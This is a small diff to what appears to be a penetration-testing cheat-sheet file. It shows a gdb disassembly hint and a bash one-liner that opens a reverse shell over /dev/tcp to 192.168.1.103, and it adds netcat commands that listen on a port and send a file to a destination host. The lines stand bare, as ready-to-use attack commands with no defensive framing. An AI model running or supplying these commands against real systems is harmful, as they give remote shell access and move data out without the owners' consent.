@@ -33,3 +33,9 @@ gdb > disas all or disas main or disas xxxx
 --------------------------
 
 0<&121-;exec 121<>/dev/tcp/192.168.1.103/1111;sh <&121 >&121 2>&121>
+
+--------------------------
+
+nc -l -p 1234 > out.file
+
+nc -w 3 [destination] 1234 < out.file
